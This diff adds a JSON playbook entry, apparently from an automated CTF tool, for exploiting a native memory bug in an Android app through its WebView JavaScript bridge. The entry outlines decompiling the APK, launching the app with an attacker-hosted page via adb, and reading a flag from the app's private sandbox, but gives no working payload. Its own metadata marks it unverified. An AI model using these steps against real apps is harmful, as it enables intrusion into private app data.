@@ -1,0 +1,392 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "WebView pwn",
+    "addJavascriptInterface",
+    "Android JNI pwn",
+    "JavaScript bridge"
+  ],
+  "related_techniques": [
+    "android-reversing",
+    "native-heap-exploitation"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Bridge methods and URL control",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Native crash/primitive proof",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Flag read from the app sandbox",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Bridge callable from attacker page",
+      "Native primitive achieved",
+      "Flag read"
+    ],
+    "artifacts": [
+      "exploit.html",
+      "logcat",
+      "tombstone"
+    ],
+    "confidence": "medium"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Bridge method not exposed",
+      "likely_cause": "API level or @JavascriptInterface missing",
+      "alternative": "Check minSdk and dynamic bridge registration",
+      "next_technique": "android-reversing"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 60,
+    "max_minutes": 180,
+    "notes": "Native allocator reversing and device setup dominate."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-android-webview-js-bridge-pwn",
+  "technique_id": "TECH-FDA5BD79127060AA",
+  "name": "Android WebView JS bridge — native pwn through addJavascriptInterface",
+  "category": "pwn",
+  "schema_category": "",
+  "subcategory": "android",
+  "platform": "Android WebView + JNI native library",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Android",
+    "WebView",
+    "JNI",
+    "JavaScript bridge"
+  ],
+  "description": "An app exposes native functions through @JavascriptInterface and loads a URL from an intent extra. Host a page that calls the bridge, drive the vulnerable native allocator/free, and exploit it through the JavaScript API; adb launches the intent with the attacker URL.",
+  "concept": "The WebView bridge is a typed RPC into native code; if the native library trusts the JS-supplied arguments, the browser becomes a pwn harness.",
+  "objective": "Exploit a native memory bug in an Android app through its WebView JavaScript interface.",
+  "prerequisites": [],
+  "indicators": [
+    "@JavascriptInterface methods",
+    "loadUrl from intent/getIntent extra",
+    "Native .so with allocator/free bugs",
+    "No URL allowlist"
+  ],
+  "flag_method": {
+    "method": "Read the flag through the native primitive or app sandbox.",
+    "location": "App private files or /data/data/<package>/.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "addJavascriptInterface exposes a typed native RPC surface.",
+    "An intent-controlled URL turns the WebView into an attacker page.",
+    "adb + logcat is the fastest exploit loop."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from the source writeup; not independently executed.",
+    "evidence": "local corpus writeup",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T15:57:34.417700+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from the source writeup; not independently executed. local corpus writeup",
+  "when": {
+    "signals": [
+      "WebView",
+      "addJavascriptInterface",
+      "JNI native library",
+      "intent URL"
+    ],
+    "services": [],
+    "os": "android",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "decompile",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Find the bridge and URL control",
+      "action": "Decompile the APK, list @JavascriptInterface methods, and confirm the URL source.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "jadx -d {workspace}/jadx {attachment}; grep -RIn 'JavascriptInterface\\|loadUrl\\|getStringExtra' {workspace}/jadx | head -30",
+      "commands": [
+        {
+          "shell": "jadx -d {workspace}/jadx {attachment}; grep -RIn 'JavascriptInterface\\|loadUrl\\|getStringExtra' {workspace}/jadx | head -30",
+          "description": "",
+          "expected": "Bridge methods and an intent-controlled URL load."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Bridge methods and an intent-controlled URL load.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use apktool smali if jadx misses dynamic registration.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "harness",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Build the adb harness",
+      "action": "Launch the activity with the attacker URL and capture logcat.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "adb shell am start -n <package>/.MainActivity --es url 'http://{lhost}/exploit.html'; adb logcat -d | tail -50",
+      "commands": [
+        {
+          "shell": "adb shell am start -n <package>/.MainActivity --es url 'http://{lhost}/exploit.html'; adb logcat -d | tail -50",
+          "description": "",
+          "expected": "The WebView loads the page and the bridge is callable."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The WebView loads the page and the bridge is callable.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use `adb reverse`/port forwarding if the device cannot reach the host.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Drive the native bug from JavaScript",
+      "action": "Call the bridge with crafted sizes/indices to hit the allocator/free bug and build a read/write primitive.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "# exploit.html: call window.<bridge>.<method>(...) with crafted arguments",
+      "commands": [
+        {
+          "shell": "# exploit.html: call window.<bridge>.<method>(...) with crafted arguments",
+          "description": "",
+          "expected": "Crash or primitive confirmed in logcat/tombstone."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Crash or primitive confirmed in logcat/tombstone.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Reverse the native library in Ghidra to map the exact argument constraints.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "order": 4,
+      "phase": "verification",
+      "title": "Read the flag",
+      "action": "Use the primitive to read the app's private flag file or execute a command.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "adb shell run-as <package> cat files/flag 2>/dev/null || adb shell cat /data/data/<package>/flag",
+      "commands": [
+        {
+          "shell": "adb shell run-as <package> cat files/flag 2>/dev/null || adb shell cat /data/data/<package>/flag",
+          "description": "",
+          "expected": "The flag from the app sandbox."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The flag from the app sandbox.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Escalate the primitive to code execution if the flag is not directly readable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "decompile",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Find the bridge and URL control",
+      "action": "Decompile the APK, list @JavascriptInterface methods, and confirm the URL source.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "jadx -d {workspace}/jadx {attachment}; grep -RIn 'JavascriptInterface\\|loadUrl\\|getStringExtra' {workspace}/jadx | head -30",
+      "commands": [
+        {
+          "shell": "jadx -d {workspace}/jadx {attachment}; grep -RIn 'JavascriptInterface\\|loadUrl\\|getStringExtra' {workspace}/jadx | head -30",
+          "description": "",
+          "expected": "Bridge methods and an intent-controlled URL load."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Bridge methods and an intent-controlled URL load.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use apktool smali if jadx misses dynamic registration.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "harness",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Build the adb harness",
+      "action": "Launch the activity with the attacker URL and capture logcat.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "adb shell am start -n <package>/.MainActivity --es url 'http://{lhost}/exploit.html'; adb logcat -d | tail -50",
+      "commands": [
+        {
+          "shell": "adb shell am start -n <package>/.MainActivity --es url 'http://{lhost}/exploit.html'; adb logcat -d | tail -50",
+          "description": "",
+          "expected": "The WebView loads the page and the bridge is callable."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The WebView loads the page and the bridge is callable.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use `adb reverse`/port forwarding if the device cannot reach the host.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Drive the native bug from JavaScript",
+      "action": "Call the bridge with crafted sizes/indices to hit the allocator/free bug and build a read/write primitive.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "# exploit.html: call window.<bridge>.<method>(...) with crafted arguments",
+      "commands": [
+        {
+          "shell": "# exploit.html: call window.<bridge>.<method>(...) with crafted arguments",
+          "description": "",
+          "expected": "Crash or primitive confirmed in logcat/tombstone."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Crash or primitive confirmed in logcat/tombstone.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Reverse the native library in Ghidra to map the exact argument constraints.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "order": 4,
+      "phase": "verification",
+      "title": "Read the flag",
+      "action": "Use the primitive to read the app's private flag file or execute a command.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "adb shell run-as <package> cat files/flag 2>/dev/null || adb shell cat /data/data/<package>/flag",
+      "commands": [
+        {
+          "shell": "adb shell run-as <package> cat files/flag 2>/dev/null || adb shell cat /data/data/<package>/flag",
+          "description": "",
+          "expected": "The flag from the app sandbox."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The flag from the app sandbox.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Escalate the primitive to code execution if the flag is not directly readable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "jadx",
+    "apktool",
+    "adb",
+    "ghidra",
+    "pwntools"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T15:57:34.418038+00:00",
+  "updated_at": "2026-12-02T15:57:34.418047+00:00"
+}
